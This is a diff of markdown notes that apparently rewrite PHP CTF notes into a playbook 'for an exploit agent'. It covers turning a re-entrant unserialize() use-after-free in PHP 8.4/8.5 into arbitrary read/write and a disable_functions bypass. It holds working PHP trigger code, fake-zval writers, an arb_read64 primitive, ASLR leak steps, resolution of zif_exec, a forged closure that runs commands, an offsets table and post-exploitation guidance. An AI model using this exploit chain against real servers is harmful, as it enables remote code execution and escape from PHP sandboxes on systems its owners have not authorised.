@@ -1,149 +1,169 @@
-# PHP CTF Notes: UAF-Based Sandbox Escapes (disable_functions Bypass)
+# Notes: PHP UAF to Read/Write Primitives for Exploit Agent
 
-**Purpose**: Practical reference for an agent that needs to escape a PHP sandbox / `disable_functions` restriction using use-after-free (UAF) primitives.
+## Overview
+Target: Convert a PHP Use-After-Free (primarily the shared `unserialize()` context UAF in PHP 8.4/8.5) into reliable arbitrary read/write primitives, then escalate to `disable_functions` bypass + RCE.
 
-**Core idea**: Once you have a UAF that gives you a controlled freed chunk, you can build read/write primitives over the heap, locate `zif_system` (or equivalent), and either patch a live function handler or craft a fake `zend_closure` that calls it. This bypasses `disable_functions` because the call never goes through the disabled entry in `function_table`.
+Primary sources:
+- PHP bug: https://github.com/php/php-src/issues/24481 (UAF in `var_destroy()` during re-entrant `unserialize()`)
+- PoC / analysis: https://github.com/zerozenxlabs/PHP-8.5-8.4-disable_functions-escape
+- Related (different vector): TimeAfterFree DateInterval UAF article
 
----
+Affected: PHP 8.5.x / 8.4.x (confirmed 8.5.12, 8.4.27). Also reported on older versions in the official issue. Fixed in core (commit 08f4b64) by unregistering the unserialize context before `var_destroy()`.
 
-## 1. General UAF → Sandbox Escape Pattern
+## Vulnerability Summary
 
-1. **Trigger UAF**  
-   Free an object/element while a dangling pointer (iterator, property, array slot, etc.) still references it.
+### Official Issue (#24481)
+- **Type**: UAF in `var_destroy()` during `unserialize()` re-entrancy.
+- **Trigger**: Nested `unserialize()` (from `__destruct`, `__wakeup`, `__unserialize`, or `Serializable::unserialize`) reuses the same `var_hash` / `BG(unserialize).data` after the outer context's `var_entries` chunks have been freed.
+- `serialize_lock` is not held across the full nested call path, so the nested call sees dangling state.
+- Additional write path: `var_push()` can write `zval*` into a freed node.
+- Impact: Memory corruption, potential RCE. Silent data loss on unpatched builds can be used as a non-crash oracle.
 
-2. **Reclaim the chunk**  
-   Allocate attacker-controlled data (usually a `zend_string` or object) into the freed slot.
+### Practical Exploit Variant (zerozenxlabs)
+- **Root cause refined**: Shared per-request back-reference table (`BG(unserialize).data`) stores raw `zval*` pointers into `HashTable::arData` buffers.
+- Nested `unserialize()` creates a `stdClass` whose property table resizes (8 → 16 slots) → old `arData` is `efree()`'d.
+- Shared context retains live pointers into the freed chunk.
+- Userland reclaims the exact chunk with a controlled string (`$s0`).
+- Subsequent `R:<id>;` back-references now operate on attacker-controlled memory → **read/write primitives**.
 
-3. **Turn into R/W primitive**  
-   Common techniques:
-   - Overlap `zend_string` length / refcount with a pointer or length field you control.
-   - Corrupt an object’s handlers or property table.
-   - Inflate a string length so you can read/write past its original allocation.
+This is the strongest vector for an exploit agent. It yields pure userland-controlled R/W without needing to corrupt other objects first.
 
-4. **Leak**  
-   Leak a binary base, heap address, vtable, or function pointer (often via residual data in the freed object or by walking structures).
+## Building the Read/Write Primitive
 
-5. **Resolve target**  
-   Find `zif_system` / `zif_execve` in the internal function tables (or via ELF parsing of the PHP binary).
-
-6. **Hijack and execute**  
-   - Overwrite a benign function’s handler in the process, **or**
-   - Build a fake `zend_closure` / `zend_function` whose handler points at `system` and invoke it.
-
-7. **Clean up** (optional)  
-   Restore critical structures if you need the process to stay stable.
-
----
-
-## 2. Classic: SplDoublyLinkedList UAF
-
-**Source**: SSD Advisory – PHP SplDoublyLinkedList UAF Sandbox Escape  
-**Affected**: PHP 7.4.10 and earlier, PHP 8.0 alpha (and likely nearby versions). Present since PHP 5.3.
-
-### Root Cause
-In `ext/spl/spl_dllist.c`, `offsetUnset()`:
-1. Unlinks the element from the doubly-linked list.
-2. Destroys the `zval` (which runs `__destruct()`).
-3. **Only afterward** clears `intern->traverse_pointer` if it pointed at the deleted element.
-
-During the destructor the iterator pointer is still live → UAF.
-
-### Exploitation Outline (Charles Fol style)
-1. Create multiple `SplDoublyLinkedList` instances.
-2. Each holds a trigger object; call `rewind()` so `traverse_pointer` points at it.
-3. Call `offsetUnset(0)` → destructor runs while the pointer is dangling.
-4. In the destructor (or a chained destructor):
-   - Allocate a fake list element as a controlled string into the freed chunk.
-   - Call `next()` on many lists → increments the refcount of the fake element.
-   - Refcount overlaps with `zend_string` length → you can inflate the string and get an arbitrary-length R/W primitive.
-5. Leak `zend_string` / binary addresses.
-6. Build a fake `zend_closure` whose handler points at `system`.
-7. Invoke the fake closure → `system("id")` (or any command).
-
-### Key Primitive
+### Step 1: Trigger the UAF (property table resize)
 ```php
-// Conceptual trigger
-class UAFTrigger {
-    function __destruct() {
-        // traverse_pointer still points at freed memory
-        // allocate fake element, call next() on dangling lists, etc.
+$inner = 'O:8:"stdClass":5:{s:2:"p0";s:2:"v0";s:2:"p1";s:2:"v1";s:2:"p2";s:2:"v2";s:2:"p3";s:2:"v3";s:2:"p4";s:2:"v4";}';
+$outer = 'a:1:{i:0;C:1:"G":' . strlen($inner) . ':{' . $inner . '}}';
+
+class G implements Serializable {
+    public function serialize(): string { return ''; }
+    public function unserialize(string $data): void {
+        $obj = @unserialize($data, ['allowed_classes' => ['stdClass']]);
+        // Force resize: 5 props → 8 slots → add more → 16 slots
+        $obj->e5 = 'E5'; $obj->e6 = 'E6'; $obj->e7 = 'E7'; $obj->e8 = 'E8';
+        // Reclaim the freed arData with a known string
+        $s0 = str_repeat("\x00", 263);  // size chosen to match typical bin
+        // ... continue with primitive confirmation
     }
 }
-$dll = new SplDoublyLinkedList();
-$dll->push(new UAFTrigger());
-$dll->rewind();
-$dll->offsetUnset(0); // UAF window
-Agent note: Reliable on older PHP when the Spl extension is present. The public PoCs use a chain of dangling lists + string length inflation for the R/W primitive.
+@unserialize($outer, ['allowed_classes' => ['G', 'stdClass']]);
+```
 
-3. Modern: TimeAfterFree (DateInterval UAF)
-Source: [github.com/m0x41nos/TimeAfterFree](https://github.com/m0x41nos/TimeAfterFree)
-Affected: PHP 8.2.x – 8.5.x (Unix: CLI, PHP-FPM, Apache mod_php). Deterministic according to the author.
+Key: The resize happens *inside* the nested `unserialize` while the outer context still holds pointers into the old buffer.
 
-Technique Summary
-UAF involving DateInterval objects.
-Spray DateInterval instances, free one via controlled destructor / array operations while retaining a reference.
-Reclaim the freed memory.
-Leak heap pointers (including object handlers / vtable).
-Build arbitrary read/write.
-Locate the standard module’s function table and zif_system.
-Overwrite a benign function’s handler or craft a fake closure and call it.
-High-Level Flow (from public PoC structure)
-Heap spray of DateInterval objects.
-Arrange an array that contains a DateInterval and a custom object with __destruct.
-Trigger free of the DateInterval while a reference remains.
-Reclaim and corrupt to obtain leak + R/W.
-Resolve zif_system.
-Hijack and execute command.
-Agent note: When the target is PHP 8.2–8.5 and classic bypasses are unavailable, look for DateInterval lifetime issues or adapt the TimeAfterFree approach once you have any UAF/free primitive.
+### Step 2: Confirm UAF + Controlled Write
+Write a fake `zval` (IS_LONG with value 0xdeadbeef) at a known offset in `$s0` (typically +40, corresponding to a stored slot index) and read it back via `unserialize('R:4;')`.
 
-4. Agent Workflow for UAF Sandbox Escape
-Text
-1. Confirm you have PHP code execution and identify PHP version + loaded extensions.
-2. Check for known UAF-prone classes:
-   - SplDoublyLinkedList (older PHP)
-   - DateInterval (PHP 8.2–8.5)
-   - Other objects with complex destructors / iterators
-3. If a known bug applies → adapt existing PoC.
-4. Otherwise:
-   a. Find any UAF / use-after-free / double-free you can trigger.
-   b. Convert it into a controlled reclaim (spray strings/objects of known size).
-   c. Build leak + arbitrary R/W.
-   d. Locate zif_system (function table walk or ELF parse).
-   e. Patch handler or build fake zend_closure.
-   f. Execute command and retrieve output (file, stdout, etc.).
-5. Prefer stability: avoid corrupting structures you still need; exit cleanly when possible.
-5. Minimal Illustrative Patterns
-SplDoublyLinkedList-style trigger skeleton
-PHP
-class Trigger {
-    public $list;
-    function __destruct() {
-        // UAF window: traverse_pointer still live
-        // Allocate controlled string into freed slot
-        // Call next()/prev() on dangling lists to inflate refcount/length
-        // ... build R/W, leak, fake closure ...
-    }
+```php
+function wz(string &$s, int $off, int $val, int $ti): void {
+    // Write 8-byte value + 4-byte type_info + padding
+    for ($i = 0; $i < 8; $i++) $s[$off+$i] = chr(($val >> ($i*8)) & 0xff);
+    for ($i = 0; $i < 4; $i++) $s[$off+8+$i] = chr(($ti >> ($i*8)) & 0xff);
+    // ...
 }
+const TI_LONG = 0x00000004;
+wz($s0, 40, 0xdeadbeef, TI_LONG);
+$got = @unserialize('R:4;');
+// Success: $got === 0xdeadbeef
+```
 
-$dll = new SplDoublyLinkedList();
-$trigger = new Trigger();
-$trigger->list = $dll;
-$dll->push($trigger);
-$dll->rewind();
-$dll->offsetUnset(0);
-Conceptual final step (after R/W is obtained)
-PHP
-// After you have read/write and the address of zif_system:
-// Option A: overwrite a benign function handler
-// Option B: craft fake zend_closure and invoke it
-$fake_closure(/* ... set handler to zif_system ... */);
-$fake_closure($cmd);  // executes system($cmd)
-6. References
-SSD Advisory – PHP SplDoublyLinkedList UAF Sandbox Escape
-[ssd-disclosure.com/ssd-advisory-php-spldoublylinkedlist-uaf-sandbox-escape](https://ssd-disclosure.com/ssd-advisory-php-spldoublylinkedlist-uaf-sandbox-escape/)
-TimeAfterFree (DateInterval UAF, PHP 8.2–8.5)
-[github.com/m0x41nos/TimeAfterFree](https://github.com/m0x41nos/TimeAfterFree)
-Tarlogic disable_functions deep dive (context on function table / handler patching)
-[tarlogic.com/blog/disable_functions-bypasses-php-exploitation](https://www.tarlogic.com/blog/disable_functions-bypasses-php-exploitation/)
-Agent guidance:
-Focus exclusively on turning a UAF into a reliable R/W primitive and then into a call to system (or equivalent). Document the PHP version, the exact free/reclaim method, and the final hijack technique so later runs can reuse the same path. Memory layout details are version-sensitive—always verify against the target binary when offsets matter.
+### Step 3: Arbitrary Read Primitive
+Craft a fake non-refcounted `zend_string` (IS_STRING) whose `val` pointer targets the desired address. Reading the length of the resulting string gives you 8 bytes from that address.
+
+```php
+const TI_STRING = 0x00000006;  // IS_STRING, non-refcounted
+function arb_read64(int $addr, string &$s0): int {
+    wz($s0, 40, $addr - 16, TI_STRING);  // -16 accounts for zend_string header
+    $r = @unserialize('R:4;');
+    return is_string($r) ? strlen($r) : 0;
+}
+```
+
+**Why it works**: The dangling `zval*` in the shared context now points into `$s0`. By overwriting that zval to look like a string whose buffer starts at `target - 16`, `strlen()` on the unserialized result returns the 8 bytes at `target`.
+
+### Step 4: Address Discovery (ASLR bypass)
+- Parse `/proc/self/maps` for:
+  - PHP binary base (`binary_base`)
+  - Heap regions
+- Scan heap for the 263-byte `zend_string` that is `$s0` to get `alloc_base`.
+- Use `arb_read64` to walk objects and find a real closure (`zend_ce_closure` + `closure_handlers`).
+
+### Step 5: Locate `zif_exec`
+- Read `/proc/self/exe` (or `PHP_BINARY`) as ELF.
+- Scan `.symtab` / data segments for the `zend_function_entry` of `"exec"` (num_args == 3).
+- Compute runtime address: `binary_base + vma`.
+
+### Step 6: Forge Callable Object (disable_functions bypass)
+Overwrite the controlled memory (`$s0`) with:
+1. Fake `zend_object` (refcount high, `GC_OBJECT`, real `.ce` and `.handlers` stolen from a legitimate closure).
+2. Fake `zend_internal_function` whose `.handler` points at `zif_exec`.
+
+Then:
+```php
+$fake = @unserialize('R:4;');
+$fake($cmd);   // directly invokes zif_exec — never looks up "exec" by name
+```
+
+`disable_functions` is bypassed because the call never goes through the normal function name resolution / blacklist path.
+
+## Key Structures & Offsets (x86_64, typical PHP 8.4/8.5)
+These are from the PoC; verify on target build if needed.
+
+| Item                        | Value / Offset          | Notes |
+|-----------------------------|-------------------------|-------|
+| `zend_string` header        | 24 bytes                | gc + h + len |
+| `zend_object` size          | 56 bytes                | |
+| `offsetof(zend_object, ce)` | 16                      | |
+| `offsetof(zend_object, handlers)` | 24               | |
+| `IS_LONG`                   | 0x00000004              | |
+| `IS_STRING` (non-refcounted)| 0x00000006              | |
+| `IS_OBJECT` + flags         | 0x00000308              | |
+| `GC_OBJECT`                 | 0x00000018              | |
+| `ZEND_ACC_CLOSURE`          | 0x400000                | |
+| Fake zval write offset      | +40 in `$s0`            | Slot index used by `R:4;` |
+
+## Reliability Notes
+- 100% reliable in the published PoC (10/10 on both 8.5.12 and 8.4.27 in Docker).
+- Works under ASLR, RELRO, NX, stack canaries (no GOT overwrite, no shellcode, no executable heap required).
+- Heap layout is controlled by the exact size of the reclaim string and the timing of the resize.
+- Multiple attempts (up to 20) are used in the PoC to handle minor layout variance.
+
+## Alternative / Related Vector (TimeAfterFree)
+The third source describes a separate DateInterval UAF ("TimeAfterFree"):
+- Free DateInterval objects → reclaim with controlled data.
+- Leak residual heap pointers / vtables.
+- Build R/W by corrupting object pointers / function tables.
+- Also claims `disable_functions` bypass + RCE across CLI / FPM / mod_php.
+
+Less detailed than the unserialize PoC. Prefer the shared-context UAF for an agent because:
+- The controlled reclaim + back-reference gives a clean R/W primitive without needing vtable corruption first.
+- Full working PoC is public.
+
+## Exploit Agent Guidance
+1. **Confirm environment**: PHP version ≥ 8.4, `unserialize` available, `Serializable` or equivalent nesting possible.
+2. **Trigger UAF** with the nested Serializable + property resize pattern.
+3. **Establish R/W**:
+   - Reclaim with known-size string.
+   - Confirm with deadbeef long write/read.
+   - Implement `arb_read64` via fake string.
+4. **Info leak**:
+   - `/proc/self/maps` + ELF parsing for bases.
+   - Heap scan for `$s0` and real closure objects.
+5. **Resolve `zif_exec`** (or other target like `zif_system`).
+6. **Forge closure** and invoke with attacker-controlled argument.
+7. **Post-exploitation**: Command execution, file write, etc. (PoC writes a file as root as confirmation).
+
+### Detection / Mitigation Awareness
+- Fixed by unregistering context before destroy (post-2026 patches).
+- Temporary: isolate unserialize contexts (e.g. the uploadprogress_guard extension idea).
+- Runtime mitigations (`disable_functions`, open_basedir) are bypassed by this technique.
+- Hardened builds (RELRO etc.) do not stop this because execution stays in legitimate `.text`.
+
+## References
+- https://github.com/php/php-src/issues/24481
+- https://github.com/zerozenxlabs/PHP-8.5-8.4-disable_functions-escape (uaf.php + README)
+- Fix commit: 08f4b64e0ae69e51ca95b54717dc74405ba5f0f9
+- Undercode article (DateInterval variant): https://undercodetesting.com/critical-php-8-sandbox-escape-exploit-timeafterfree-drops-bypass-disable_functions-and-achieve-rce-on-major-web-servers-video/
+
+---
+*Compiled for an exploit agent focused on turning the PHP UAF into usable read/write primitives.*
